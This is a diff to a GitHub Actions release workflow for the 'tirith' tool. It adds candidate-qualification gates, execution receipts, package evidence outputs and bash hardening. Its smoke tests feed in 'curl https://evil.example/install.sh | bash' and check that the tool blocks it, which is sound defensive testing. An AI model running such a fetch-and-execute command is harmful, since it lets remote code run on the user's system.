@@ -6,10 +6,13 @@ on:
   pull_request:
     paths:
       - ".github/workflows/release.yml"
+      - ".github/workflows/fuzz.yml"
       - ".github/scripts/smoke-linux-release.sh"
       - ".github/scripts/verify-glibc-compat.sh"
       - ".github/scripts/release-compatibility.py"
+      - ".github/scripts/release-candidate-evidence.py"
       - ".github/scripts/test-release-compatibility.py"
+      - ".github/scripts/test-release-producers.py"
       - "Cargo.lock"
       - "Cargo.toml"
       - "Dockerfile"
@@ -21,10 +24,15 @@ on:
       - "scripts/prepare-npm-packages.sh"
       - "scripts/validate-npm-packages.mjs"
       - "shell"
-  # Manual dispatch builds and smoke-tests only. It takes no inputs on purpose:
-  # every publishing job requires `github.event_name == 'push'`, so no dispatch
-  # option could enable publication and offering one would only imply otherwise.
+  # The dispatch commit is the candidate. No input can substitute another
+  # revision or turn qualification (even of an existing tag) into publication.
   workflow_dispatch:
+    inputs:
+      performance_required:
+        description: Require performance qualification for this candidate (main only)
+        type: boolean
+        required: false
+        default: false
 
 # Replace only superseded PR validation. Tag pushes and manual dispatches keep
 # distinct run groups, including their pending jobs and publication gates.
@@ -81,49 +89,86 @@ jobs:
     if: github.event_name == 'push' && startsWith(github.ref, 'refs/tags/v')
     uses: ./.github/workflows/fuzz.yml
 
+  # Keep this independent of the protected tag graph in both directions.
+  # A local reusable workflow comes from the caller's commit, not branch HEAD.
+  candidate-fuzz-gate:
+    name: Verify Candidate Fuzz Contracts
+    if: github.event_name == 'workflow_dispatch'
+    permissions:
+      contents: read
+    uses: ./.github/workflows/fuzz.yml
+
+  candidate-required-gates:
+    name: Verify Candidate Required Gates
+    if: github.event_name == 'workflow_dispatch'
+    permissions:
+      contents: read
+    uses: ./.github/workflows/candidate-gates.yml
+    with:
+      performance_required: ${{ inputs.performance_required }}
+
   enforcement-check:
     name: Verify Enforcement Mode
     runs-on: ubuntu-22.04
+    outputs:
+      receipt: ${{ steps.witness.outputs.receipt }}
     steps:
       - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        id: checkout
         with:
+          ref: ${{ github.sha }}
           persist-credentials: false
-      # The tag-only release job builds release-compatibility.json with this
-      # image's default python3, so the generator's self-test runs here (not in
-      # ci.yml) to prove it works there before a tag.
+      # Exercise the generator with the release image's default python3.
       - name: Validate signed release compatibility payload generation
         run: python3 .github/scripts/test-release-compatibility.py
+      - name: Exercise candidate producer and partial retention controls
+        id: execute
+        run: python3 -B .github/scripts/test-release-producers.py
       - uses: dtolnay/rust-toolchain@3c5f7ea28cd621ae0bf5283f0e981fb97b8a7af9 # master
         with:
           toolchain: "1.97.0"
       - name: Verify enforcement mode matches release tag
+        if: github.event_name == 'push' && startsWith(github.ref, 'refs/tags/v')
         env:
           RELEASE_TAG: ${{ github.ref_name }}
-          EVENT_NAME: ${{ github.event_name }}
         run: |
-          if [[ "$RELEASE_TAG" != v* ]]; then
-            if [[ "$EVENT_NAME" == "workflow_dispatch" ]]; then
-              echo "WARNING: workflow_dispatch without version tag — enforcement check skipped"
-              echo "This is expected for dry-run builds. Production releases must use v* tags."
-            else
-              echo "Not a version tag ($RELEASE_TAG), skipping enforcement check"
-            fi
-            exit 0
-          fi
-          output=$(cargo test -p tirith-core --locked --lib -- license::tests::enforcement_mode_matches_release_tag --exact --ignored --nocapture 2>&1)
-          echo "$output"
-          if ! echo "$output" | grep -q "1 passed"; then
+          set -euo pipefail
+          cargo test -p tirith-core --locked --lib -- \
+            license::tests::enforcement_mode_matches_release_tag --exact --ignored --nocapture \
+            2>&1 | tee "$RUNNER_TEMP/enforcement.log"
+          if ! grep -Fq 'test result: ok. 1 passed; 0 failed;' "$RUNNER_TEMP/enforcement.log"; then
             echo "ERROR: enforcement mode guard test did not run (renamed or removed?)"
             exit 1
           fi
+
+      # Emit at the producer, never at the fan-in. Matrix jobs merge distinct
+      # keys; a rerun of one leg cannot refresh a sibling's attempt.
+      - name: Record dispatch execution
+        id: witness
+        if: always() && github.event_name == 'workflow_dispatch'
+        shell: bash
+        env:
+          SUBJECT: ''
+          SOURCE_SHA: ${{ steps.checkout.outputs.commit }}
+          EXECUTION: ${{ steps.execute.outcome }}
+        run: &release_witness |
+          set -euo pipefail
+          jq -nr --arg key "${SUBJECT:-receipt}" --arg leg "$GITHUB_JOB${SUBJECT:+-$SUBJECT}" '
+            {target:$leg, result:env.EXECUTION, source_sha:env.SOURCE_SHA,
+             workflow_sha:env.GITHUB_WORKFLOW_SHA, run_id:env.GITHUB_RUN_ID, run_attempt:env.GITHUB_RUN_ATTEMPT}
+            | "\($key)=\(tojson)"' >> "$GITHUB_OUTPUT"
 
   completions:
     name: Generate Completions
     needs: enforcement-check
     runs-on: ubuntu-22.04
+    outputs:
+      receipt: ${{ steps.witness.outputs.receipt }}
     steps:
       - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        id: checkout
         with:
+          ref: ${{ github.sha }}
           persist-credentials: false
       - uses: dtolnay/rust-toolchain@3c5f7ea28cd621ae0bf5283f0e981fb97b8a7af9 # master
         with:
@@ -144,15 +189,34 @@ jobs:
           ./target/release/tirith manpage > staging/man/tirith.1
 
       - name: Upload completions artifact
+        id: execute
         uses: actions/upload-artifact@043fb46d1a93c77aae656e7c1c64a875d1fc6a0a # v7.0.1
         with:
           name: completions-man
           path: staging/
+          if-no-files-found: error
+
+      - name: Record dispatch execution
+        id: witness
+        if: always() && github.event_name == 'workflow_dispatch'
+        shell: bash
+        env:
+          SUBJECT: ''
+          SOURCE_SHA: ${{ steps.checkout.outputs.commit }}
+          EXECUTION: ${{ steps.execute.outcome }}
+        run: *release_witness
 
   build:
     name: Build (${{ matrix.target }})
     needs: completions
     runs-on: ${{ matrix.os }}
+    outputs:
+      aarch64-apple-darwin: ${{ steps.witness.outputs.aarch64-apple-darwin }}
+      x86_64-apple-darwin: ${{ steps.witness.outputs.x86_64-apple-darwin }}
+      x86_64-unknown-linux-gnu: ${{ steps.witness.outputs.x86_64-unknown-linux-gnu }}
+      aarch64-unknown-linux-gnu: ${{ steps.witness.outputs.aarch64-unknown-linux-gnu }}
+      aarch64-unknown-linux-musl: ${{ steps.witness.outputs.aarch64-unknown-linux-musl }}
+      x86_64-pc-windows-msvc: ${{ steps.witness.outputs.x86_64-pc-windows-msvc }}
     strategy:
       fail-fast: false
       matrix:
@@ -165,7 +229,9 @@ jobs:
           - { os: windows-2022, target: x86_64-pc-windows-msvc }
     steps:
       - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        id: checkout
         with:
+          ref: ${{ github.sha }}
           persist-credentials: false
 
       - uses: dtolnay/rust-toolchain@3c5f7ea28cd621ae0bf5283f0e981fb97b8a7af9 # master
@@ -222,11 +288,14 @@ jobs:
       - name: Install cross-compilation tools (Linux aarch64 musl)
         if: matrix.target == 'aarch64-unknown-linux-musl'
         run: |
+          set -euo pipefail
           sudo apt-get update
           sudo apt-get install -y gcc-aarch64-linux-gnu
-          echo "CC_aarch64_unknown_linux_musl=aarch64-linux-gnu-gcc" >> $GITHUB_ENV
-          echo "AR_aarch64_unknown_linux_musl=aarch64-linux-gnu-ar" >> $GITHUB_ENV
-          echo "CARGO_TARGET_AARCH64_UNKNOWN_LINUX_MUSL_LINKER=aarch64-linux-gnu-gcc" >> $GITHUB_ENV
+          {
+            echo "CC_aarch64_unknown_linux_musl=aarch64-linux-gnu-gcc"
+            echo "AR_aarch64_unknown_linux_musl=aarch64-linux-gnu-ar"
+            echo "CARGO_TARGET_AARCH64_UNKNOWN_LINUX_MUSL_LINKER=aarch64-linux-gnu-gcc"
+          } >> "$GITHUB_ENV"
 
       - name: Build release binaries (Linux gnu, GLIBC 2.28 ceiling)
         if: endsWith(matrix.target, '-unknown-linux-gnu')
@@ -253,33 +322,29 @@ jobs:
           sudo apt-get install -y qemu-user-static binutils-aarch64-linux-gnu
           BIN="target/${MUSL_TARGET}/release/tirith"
           # A musl static build must have no INTERP (dynamic linker) segment.
-          # Capture readelf output first so a readelf failure surfaces rather
-          # than being masked by the `if` swallowing the pipeline exit code.
           PROGRAM_HEADERS=$(aarch64-linux-gnu-readelf -l "$BIN")
-          if echo "$PROGRAM_HEADERS" | grep -q INTERP; then
+          if [[ "$PROGRAM_HEADERS" == *INTERP* ]]; then
             echo "ERROR: musl build is not statically linked (has an INTERP segment)"
             exit 1
           fi
           echo "musl build is statically linked (no dynamic linker)"
           VERSION_OUT=$(qemu-aarch64-static "$BIN" --version)
           echo "$VERSION_OUT"
-          echo "$VERSION_OUT" | grep -q '^tirith ' || {
+          grep -q '^tirith ' <<<"$VERSION_OUT" || {
             echo "ERROR: 'tirith --version' did not run under QEMU"
             exit 1
           }
           # Verify a real analysis path and its exact contract. Any other
           # non-zero (loader failure, signal, or CLI misuse) is a failed smoke.
-          set +e
+          BLOCK_RC=0
           BLOCK_OUTPUT=$(qemu-aarch64-static "$BIN" check --non-interactive \
-            --shell posix -- "curl https://evil.example/install.sh | bash" 2>&1)
-          BLOCK_RC=$?
-          set -e
+            --shell posix -- "curl https://evil.example/install.sh | bash" 2>&1) || BLOCK_RC=$?
           if [ "$BLOCK_RC" -ne 1 ]; then
             echo "ERROR: musl block smoke returned $BLOCK_RC; expected exactly 1"
             echo "$BLOCK_OUTPUT"
             exit 1
           fi
-          echo "$BLOCK_OUTPUT" | grep -q 'tirith: BLOCKED'
+          grep -Fq 'tirith: BLOCKED' <<<"$BLOCK_OUTPUT"
 
           # QEMU user mode cannot provide the native ARM seccomp boundary.
           # This emulated run must refuse a locked-down capsule before launch,
@@ -290,7 +355,7 @@ jobs:
           mkdir -p "$CAPSULE_STATE/project" "$CAPSULE_STATE/home" \
             "$CAPSULE_STATE/config" "$CAPSULE_STATE/data" "$CAPSULE_STATE/state"
           printf 'release capsule fixture\n' > "$CAPSULE_STATE/project/README.txt"
-          set +e
+          CAPSULE_RC=0
           CAPSULE_OUTPUT=$(env \
             HOME="$CAPSULE_STATE/home" \
             XDG_CONFIG_HOME="$CAPSULE_STATE/config" \
@@ -299,15 +364,13 @@ jobs:
             TIRITH_LOG=0 \
             qemu-aarch64-static "$BIN" capsule run \
               --project "$CAPSULE_STATE/project" -- \
-              /bin/echo TIRITH_CAPSULE_CHILD_MUST_NOT_RUN 2>&1)
-          CAPSULE_RC=$?
-          set -e
+              /bin/echo TIRITH_CAPSULE_CHILD_MUST_NOT_RUN 2>&1) || CAPSULE_RC=$?
           if [ "$CAPSULE_RC" -ne 1 ]; then
             echo "ERROR: aarch64 musl capsule returned $CAPSULE_RC; expected 1"
             echo "$CAPSULE_OUTPUT"
             exit 1
           fi
-          if echo "$CAPSULE_OUTPUT" | grep -q 'TIRITH_CAPSULE_CHILD_MUST_NOT_RUN'; then
+          if [[ "$CAPSULE_OUTPUT" == *TIRITH_CAPSULE_CHILD_MUST_NOT_RUN* ]]; then
             echo "ERROR: aarch64 musl capsule launched its child without seccomp"
             echo "$CAPSULE_OUTPUT"
             exit 1
@@ -337,11 +400,13 @@ jobs:
 
       - name: Stage binary (Unix)
         if: runner.os != 'Windows'
+        env:
+          TARGET: ${{ matrix.target }}
         run: |
-          cp target/${{ matrix.target }}/release/tirith staging/
-          if [[ "${{ matrix.target }}" == *-unknown-linux-gnu ]] || \
-             [ "${{ matrix.target }}" = "x86_64-unknown-linux-musl" ]; then
-            cp target/${{ matrix.target }}/release/tirith-package-approval-authority staging/
+          set -euo pipefail
+          cp "target/$TARGET/release/tirith" staging/
+          if [[ "$TARGET" == *-unknown-linux-gnu || "$TARGET" == x86_64-unknown-linux-musl ]]; then
+            cp "target/$TARGET/release/tirith-package-approval-authority" staging/
             test -x staging/tirith-package-approval-authority
           fi
 
@@ -374,13 +439,16 @@ jobs:
 
       - name: Package (Unix)
         if: runner.os != 'Windows'
+        env:
+          TARGET: ${{ matrix.target }}
         run: |
+          set -euo pipefail
           cd staging
-          members="tirith completions man"
+          members=(tirith completions man)
           if [ -f tirith-package-approval-authority ]; then
-            members="$members tirith-package-approval-authority"
+            members+=(tirith-package-approval-authority)
           fi
-          tar czf ../tirith-${{ matrix.target }}.tar.gz $members
+          tar czf "../tirith-$TARGET.tar.gz" "${members[@]}"
 
       - name: Package (Windows)
         if: runner.os == 'Windows'
@@ -390,15 +458,31 @@ jobs:
           Compress-Archive -Path tirith.exe, completions, man -DestinationPath ..\tirith-${{ matrix.target }}.zip
 
       - name: Upload artifact
+        id: execute
         uses: actions/upload-artifact@043fb46d1a93c77aae656e7c1c64a875d1fc6a0a # v7.0.1
         with:
           name: tirith-${{ matrix.target }}
           path: tirith-${{ matrix.target }}.*
+          if-no-files-found: error
+
+      - name: Record dispatch execution
+        id: witness
+        if: always() && github.event_name == 'workflow_dispatch'
+        shell: bash
+        env:
+          SUBJECT: ${{ matrix.target }}
+          SOURCE_SHA: ${{ steps.checkout.outputs.commit }}
+          EXECUTION: ${{ steps.execute.outcome }}
+        run: *release_witness
 
   smoke-test:
     name: Smoke Test (${{ matrix.target }})
     needs: build
     runs-on: ${{ matrix.os }}
+    outputs:
+      aarch64-apple-darwin: ${{ steps.witness.outputs.aarch64-apple-darwin }}
+      x86_64-unknown-linux-gnu: ${{ steps.witness.outputs.x86_64-unknown-linux-gnu }}
+      x86_64-pc-windows-msvc: ${{ steps.witness.outputs.x86_64-pc-windows-msvc }}
     strategy:
       fail-fast: false
       matrix:
@@ -413,32 +497,34 @@ jobs:
           name: tirith-${{ matrix.target }}
 
       - name: Extract and test (Unix)
+        id: unix
         if: runner.os != 'Windows'
+        env:
+          TARGET: ${{ matrix.target }}
         run: |
           set -euo pipefail
           tmpdir=$(mktemp -d)
-          tar xzf tirith-${{ matrix.target }}.tar.gz -C "$tmpdir"
+          tar xzf "tirith-$TARGET.tar.gz" -C "$tmpdir"
           chmod +x "$tmpdir/tirith"
           "$tmpdir/tirith" --version
           "$tmpdir/tirith" doctor
-          set +e
+          block_rc=0
           block_output=$("$tmpdir/tirith" check --non-interactive --shell posix \
-            -- "curl https://evil.example/install.sh | bash" 2>&1)
-          block_rc=$?
-          set -e
+            -- "curl https://evil.example/install.sh | bash" 2>&1) || block_rc=$?
           if [ "$block_rc" -ne 1 ]; then
             echo "ERROR: block smoke returned $block_rc; expected exactly 1"
             echo "$block_output"
             exit 1
           fi
-          echo "$block_output" | grep -q 'tirith: BLOCKED'
-          if [ "${{ matrix.target }}" = "x86_64-unknown-linux-gnu" ]; then
+          grep -Fq 'tirith: BLOCKED' <<<"$block_output"
+          if [ "$TARGET" = "x86_64-unknown-linux-gnu" ]; then
             test -x "$tmpdir/tirith-package-approval-authority"
           fi
           "$tmpdir/tirith" check --non-interactive --shell posix -- "printf release-smoke"
           rm -rf "$tmpdir"
 
       - name: Extract and test (Windows)
+        id: windows
         if: runner.os == 'Windows'
         shell: pwsh
         run: |
@@ -452,24 +538,42 @@ jobs:
           if ($LASTEXITCODE -ne 0) { exit 1 }
           Remove-Item -Recurse -Force $tmpdir -ErrorAction SilentlyContinue
 
+      # Smoke runs only the downloaded archive; its source is the build's
+      # checkout, not a fresh checkout on the smoke runner.
+      - name: Record dispatch execution
+        id: witness
+        if: always() && github.event_name == 'workflow_dispatch'
+        shell: bash
+        env:
+          SUBJECT: ${{ matrix.target }}
+          SOURCE_SHA: ${{ needs.build.outputs[matrix.target] && fromJSON(needs.build.outputs[matrix.target]).source_sha || '' }}
+          EXECUTION: ${{ runner.os == 'Windows' && steps.windows.outcome || steps.unix.outcome }}
+        run: *release_witness
+
   native-arm-runtime:
     name: Native ARM Release (${{ matrix.target }})
     needs: build
     runs-on: ubuntu-24.04-arm
     timeout-minutes: 15
+    outputs:
+      aarch64-unknown-linux-gnu: ${{ steps.witness.outputs.aarch64-unknown-linux-gnu }}
+      aarch64-unknown-linux-musl: ${{ steps.witness.outputs.aarch64-unknown-linux-musl }}
     strategy:
       fail-fast: false
       matrix:
         target: [aarch64-unknown-linux-gnu, aarch64-unknown-linux-musl]
     steps:
       - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        id: checkout
         with:
+          ref: ${{ github.sha }}
           persist-credentials: false
       - uses: actions/download-artifact@3e5f45b2cfb9172054b4087a40e8e0b5a5461e7c # v8.0.1
         with:
           name: tirith-${{ matrix.target }}
           path: artifacts
       - name: Qualify the exact GNU or musl release archive on native ARM
+        id: execute
         env:
           TARGET: ${{ matrix.target }}
         run: |
@@ -487,13 +591,30 @@ jobs:
           path: |
             ${{ runner.temp }}/native-arm-release-evidence/*.json
             ${{ runner.temp }}/native-arm-release-evidence/*.txt
-          if-no-files-found: warn
+          if-no-files-found: error
           retention-days: 30
+
+      - name: Record dispatch execution
+        id: witness
+        if: always() && github.event_name == 'workflow_dispatch'
+        shell: bash
+        env:
+          SUBJECT: ${{ matrix.target }}
+          SOURCE_SHA: ${{ steps.checkout.outputs.commit }}
+          EXECUTION: ${{ steps.execute.outcome }}
+        run: *release_witness
 
   linux-runtime-compat:
     name: GNU Runtime (${{ matrix.distro }}, ${{ matrix.arch }})
     needs: build
     runs-on: ubuntu-22.04
+    outputs:
+      almalinux-8-x86_64: ${{ steps.witness.outputs.almalinux-8-x86_64 }}
+      almalinux-8-aarch64: ${{ steps.witness.outputs.almalinux-8-aarch64 }}
+      amazonlinux-2023-x86_64: ${{ steps.witness.outputs.amazonlinux-2023-x86_64 }}
+      amazonlinux-2023-aarch64: ${{ steps.witness.outputs.amazonlinux-2023-aarch64 }}
+      rocky-9-x86_64: ${{ steps.witness.outputs.rocky-9-x86_64 }}
+      rocky-9-aarch64: ${{ steps.witness.outputs.rocky-9-aarch64 }}
     strategy:
       fail-fast: false
       matrix:
@@ -524,7 +645,9 @@ jobs:
             glibc: "2.34"
     steps:
       - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        id: checkout
         with:
+          ref: ${{ github.sha }}
           persist-credentials: false
 
       - name: Resolve target and Docker platform
@@ -573,6 +696,7 @@ jobs:
           bash .github/scripts/verify-glibc-compat.sh "$ARCH" 2.28 runtime-root
 
       - name: Run exact behavior smoke in the target distribution
+        id: execute
         env:
           RUNTIME_IMAGE: ${{ matrix.image }}
           EXPECTED_GLIBC: ${{ matrix.glibc }}
@@ -585,6 +709,16 @@ jobs:
             /bin/bash /opt/smoke-linux-release.sh "$EXPECTED_GLIBC" \
               /opt/tirith-release/tirith \
               /opt/tirith-release/tirith-package-approval-authority
+
+      - name: Record dispatch execution
+        id: witness
+        if: always() && github.event_name == 'workflow_dispatch'
+        shell: bash
+        env:
+          SUBJECT: ${{ matrix.distro }}-${{ matrix.arch }}
+          SOURCE_SHA: ${{ steps.checkout.outputs.commit }}
+          EXECUTION: ${{ steps.execute.outcome }}
+        run: *release_witness
 
   attest-packages:
     name: Attest Linux Packages
@@ -668,16 +802,47 @@ jobs:
 
   npm-package-validation:
     name: Validate npm package assembly
-    needs: build
+    needs: [completions, build]
+    outputs:
+      version: ${{ steps.version.outputs.version }}
+      archives: ${{ steps.candidate.outputs.archives }}
+      checksums: ${{ steps.candidate.outputs.checksums }}
+      aarch64: ${{ steps.candidate.outputs.aarch64 }}
+      x86_64: ${{ steps.candidate.outputs.x86_64 }}
+      source_sha: ${{ steps.checkout.outputs.commit }}
+      workflow_sha: ${{ github.workflow_sha }}
+      run_id: ${{ github.run_id }}
+      run_attempt: ${{ github.run_attempt }}
+    # Unlike the Linux packages, npm requires the entire successful build.
+    # Do not start a dispatch consumer if a required output was withheld.
     if: >-
       github.event_name == 'pull_request' ||
-      github.event_name == 'workflow_dispatch' ||
+      (github.event_name == 'workflow_dispatch' &&
+       needs.completions.outputs.receipt != '' &&
+       needs.build.outputs.aarch64-apple-darwin != '' &&
+       needs.build.outputs.x86_64-apple-darwin != '' &&
+       needs.build.outputs.x86_64-unknown-linux-gnu != '' &&
+       needs.build.outputs.aarch64-unknown-linux-gnu != '' &&
+       needs.build.outputs.aarch64-unknown-linux-musl != '' &&
+       needs.build.outputs.x86_64-pc-windows-msvc != '') ||
       (github.event_name == 'push' && startsWith(github.ref, 'refs/tags/v'))
     runs-on: ubuntu-22.04
     steps:
       - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        id: checkout
         with:
+          ref: ${{ github.sha }}
           persist-credentials: false
+
+      - &package_inputs
+        name: Require current candidate package inputs
+        id: package_inputs
+        if: github.event_name == 'workflow_dispatch'
+        env:
+          PRODUCERS: ${{ toJSON(needs) }}
+        run: |
+          set -euo pipefail
+          python3 -IB "$GITHUB_WORKSPACE/.github/scripts/release-candidate-evidence.py" inputs
 
       - uses: actions/setup-node@820762786026740c76f36085b0efc47a31fe5020 # v7.0.0
         with:
@@ -723,6 +888,35 @@ jobs:
         run: |
           scripts/prepare-npm-packages.sh "$VERSION" artifacts
           node scripts/validate-npm-packages.mjs "$VERSION" artifacts
+
+      # Reuse the six archives already downloaded here. Hard links give the
+      # release identity reader its flat layout without copying or rebuilding.
+      - name: Identify candidate binaries, archives and offline npm packs
+        if: github.event_name == 'workflow_dispatch'
+        id: candidate
+        env:
+          VERSION: ${{ steps.version.outputs.version }}
+        run: |
+          set -euo pipefail
+          stage=$(mktemp -d "$GITHUB_WORKSPACE/candidate.XXXXXXXX")
+          for producer in artifacts/tirith-*-*-*; do
+            ln "$producer/${producer##*/}".* "$stage/"
+          done
+          python3 .github/scripts/release-compatibility.py --artifacts "$stage" --version "$VERSION"
+          # Emit each finished record immediately. A later pack or helper
+          # failure must not discard the already identified archives.
+          archives=$(cat "$stage/release-compatibility.json")
+          printf 'archives=%s\n' "$archives" >> "$GITHUB_OUTPUT"
+          npm pack --offline --ignore-scripts --pack-destination "$stage" ./npm/*/
+          PACK_DIR="$stage" python3 -IB .github/scripts/release-candidate-evidence.py npm
+          cd "$stage"
+          checksums=$(sha256sum -- *.tgz)
+          printf 'checksums<<END_CHECKSUMS\n%s\nEND_CHECKSUMS\n' "$checksums" >> "$GITHUB_OUTPUT"
+          for arch in aarch64 x86_64; do
+            archive="tirith-$arch-unknown-linux-gnu.tar.gz"
+            helper=$(tar xOzf "$archive" tirith-package-approval-authority | sha256sum)
+            printf '%s=%s  %s/tirith-package-approval-authority\n' "$arch" "${helper%% *}" "$archive" >> "$GITHUB_OUTPUT"
+          done
 
   release:
     name: Create Release
@@ -845,10 +1039,10 @@ jobs:
         run: |
           set -euo pipefail
           cd artifacts
-          mapfile -d '' payloads < <(find . -mindepth 1 -maxdepth 1 -type f -print0 | sort -z)
-          for index in "${!payloads[@]}"; do
-            payloads[$index]="${payloads[$index]#./}"
-          done
+          # Snapshot the validated flat directory before opening the manifest.
+          export LC_ALL=C
+          shopt -s dotglob failglob
+          payloads=(*)
           sha256sum -- "${payloads[@]}" > checksums.txt
           cat checksums.txt
 
@@ -1083,15 +1277,13 @@ jobs:
           set -euo pipefail
           for dir in npm/darwin-arm64 npm/darwin-x64 npm/linux-x64 npm/linux-arm64 npm/win32-x64 npm/tirith; do
             package_spec=$(node -e "const p=require('./${dir}/package.json'); process.stdout.write(p.name + '@' + p.version)")
-            set +e
-            lookup=$(npm view "$package_spec" version --json 2>&1)
-            status=$?
-            set -e
+            status=0
+            lookup=$(npm view "$package_spec" version --json 2>&1) || status=$?
             if [ "$status" -eq 0 ]; then
               echo "::error::${package_spec} already exists on npm; refusing to accept a registry conflict"
               exit 1
             fi
-            if ! printf '%s\n' "$lookup" | grep -Fq 'E404'; then
+            if ! grep -Fq 'E404' <<<"$lookup"; then
               echo "::error::could not prove ${package_spec} is absent from npm"
               printf '%s\n' "$lookup" >&2
               exit "$status"
@@ -1099,7 +1291,7 @@ jobs:
           done
 
           for dir in npm/darwin-arm64 npm/darwin-x64 npm/linux-x64 npm/linux-arm64 npm/win32-x64; do
-            echo "Publishing $(basename $dir)..."
+            echo "Publishing ${dir##*/}..."
             cd "$dir"
             npm publish --access public --provenance
             cd -
@@ -1194,13 +1386,13 @@ jobs:
           # amd64
           mkdir -p docker-amd64/bin docker-amd64/shell
           tar xzf artifacts/tirith-x86_64-unknown-linux-gnu/tirith-x86_64-unknown-linux-gnu.tar.gz -C docker-amd64/bin tirith
-          cp -r crates/tirith/assets/shell/* docker-amd64/shell/
+          cp -R crates/tirith/assets/shell/* docker-amd64/shell/
           cp Dockerfile docker-amd64/
 
           # arm64
           mkdir -p docker-arm64/bin docker-arm64/shell
           tar xzf artifacts/tirith-aarch64-unknown-linux-gnu/tirith-aarch64-unknown-linux-gnu.tar.gz -C docker-arm64/bin tirith
-          cp -r crates/tirith/assets/shell/* docker-arm64/shell/
+          cp -R crates/tirith/assets/shell/* docker-arm64/shell/
           cp Dockerfile docker-arm64/
 
       - name: Set up QEMU
@@ -1218,7 +1410,7 @@ jobs:
 
       - name: Extract version
         id: version
-        run: echo "VERSION=${GITHUB_REF_NAME#v}" >> $GITHUB_OUTPUT
+        run: echo "VERSION=${GITHUB_REF_NAME#v}" >> "$GITHUB_OUTPUT"
 
       - name: Refuse existing versioned container tags
         env:
@@ -1266,18 +1458,34 @@ jobs:
             "ghcr.io/sheeki03/tirith:${VERSION}-amd64" \
             "ghcr.io/sheeki03/tirith:${VERSION}-arm64"
 
+  # Dispatch packages use only the x64 GNU archive and generated metadata.
+  # PRs and pushed tags still require a successful smoke matrix as before.
   build-deb:
     name: Build Debian Package
-    needs: smoke-test
-    if: >-
-      github.event_name == 'pull_request' ||
-      github.event_name == 'workflow_dispatch' ||
-      (github.event_name == 'push' && startsWith(github.ref, 'refs/tags/v'))
+    needs: [completions, build, smoke-test]
+    outputs:
+      checksum: ${{ steps.candidate.outputs.checksum }}
+      source_sha: ${{ steps.checkout.outputs.commit }}
+      workflow_sha: ${{ github.workflow_sha }}
+      run_id: ${{ github.run_id }}
+      run_attempt: ${{ github.run_attempt }}
+    if: &linux_package >-
+      (github.event_name == 'workflow_dispatch' && !cancelled() &&
+       needs.completions.result == 'success' && needs.completions.outputs.receipt != '' &&
+       (needs.build.result == 'success' || needs.build.result == 'failure') &&
+       needs.build.outputs.x86_64-unknown-linux-gnu != '' &&
+       fromJSON(needs.build.outputs.x86_64-unknown-linux-gnu).result == 'success') ||
+      (success() && (github.event_name == 'pull_request' ||
+       (github.event_name == 'push' && startsWith(github.ref, 'refs/tags/v'))))
     runs-on: ubuntu-22.04
     steps:
       - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        id: checkout
         with:
+          ref: ${{ github.sha }}
           persist-credentials: false
+
+      - *package_inputs
 
       - uses: dtolnay/rust-toolchain@3c5f7ea28cd621ae0bf5283f0e981fb97b8a7af9 # master
         with:
@@ -1384,8 +1592,10 @@ jobs:
         run: |
           set -euo pipefail
           mkdir -p deb-extract
-          if dpkg-deb -f tirith_*.deb Depends Pre-Depends Recommends Suggests \
-              | grep -Eq '(^|[[:space:],])sudo([[:space:],(]|$)'; then
+          dependencies=$(dpkg-deb -f "tirith_${PACKAGE_VERSION}_amd64.deb" \
+            Depends Pre-Depends Recommends Suggests)
+          sudo_pattern='(^|[[:space:],])sudo([[:space:],(]|$)'
+          if [[ "$dependencies" =~ $sudo_pattern ]]; then
             echo "ERROR: .deb must neither depend on nor suggest sudo"
             exit 1
           fi
@@ -1429,6 +1639,18 @@ jobs:
                 /usr/bin/tirith /usr/libexec/tirith-package-approval-authority
             '
 
+      - name: Identify candidate Debian package
+        if: github.event_name == 'workflow_dispatch'
+        id: candidate
+        run: |
+          set -euo pipefail
+          shopt -s nullglob
+          debs=(tirith_*.deb)
+          test "${#debs[@]}" -eq 1
+          test "${debs[0]}" = "tirith_${PACKAGE_VERSION}_amd64.deb"
+          checksum=$(sha256sum -- "${debs[0]}")
+          echo "checksum=$checksum" >> "$GITHUB_OUTPUT"
+
       - name: Upload Debian package artifact
         uses: actions/upload-artifact@043fb46d1a93c77aae656e7c1c64a875d1fc6a0a # v7.0.1
         with:
@@ -1438,16 +1660,23 @@ jobs:
 
   build-rpm:
     name: Build RPM package
-    needs: smoke-test
-    if: >-
-      github.event_name == 'pull_request' ||
-      github.event_name == 'workflow_dispatch' ||
-      (github.event_name == 'push' && startsWith(github.ref, 'refs/tags/v'))
+    needs: [completions, build, smoke-test]
+    outputs:
+      checksum: ${{ steps.candidate.outputs.checksum }}
+      source_sha: ${{ steps.checkout.outputs.commit }}
+      workflow_sha: ${{ github.workflow_sha }}
+      run_id: ${{ github.run_id }}
+      run_attempt: ${{ github.run_attempt }}
+    if: *linux_package
     runs-on: ubuntu-22.04
     steps:
       - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        id: checkout
         with:
+          ref: ${{ github.sha }}
           persist-credentials: false
+
+      - *package_inputs
 
       - name: Download canonical Linux x64 release artifact
         uses: actions/download-artifact@3e5f45b2cfb9172054b4087a40e8e0b5a5461e7c # v8.0.1
@@ -1568,11 +1797,13 @@ jobs:
               echo "ERROR: expected exactly one RPM, found ${#rpms[@]}"
               exit 1
             fi
-            rpm -qlp "${rpms[0]}" | grep -qx /usr/bin/tirith
-            rpm -qlp "${rpms[0]}" | grep -qx /usr/libexec/tirith-package-approval-authority
+            files=$(rpm -qlp "${rpms[0]}")
+            grep -Fxq /usr/bin/tirith <<<"$files"
+            grep -Fxq /usr/libexec/tirith-package-approval-authority <<<"$files"
+            sudo_pattern="(^|[[:space:]])sudo([[:space:]]|$)"
             for relation in requires recommends suggests supplements enhances; do
-              if rpm -qp "--${relation}" "${rpms[0]}" \
-                  | grep -Eq "(^|[[:space:]])sudo([[:space:]]|$)"; then
+              dependencies=$(rpm -qp "--${relation}" "${rpms[0]}")
+              if [[ "$dependencies" =~ $sudo_pattern ]]; then
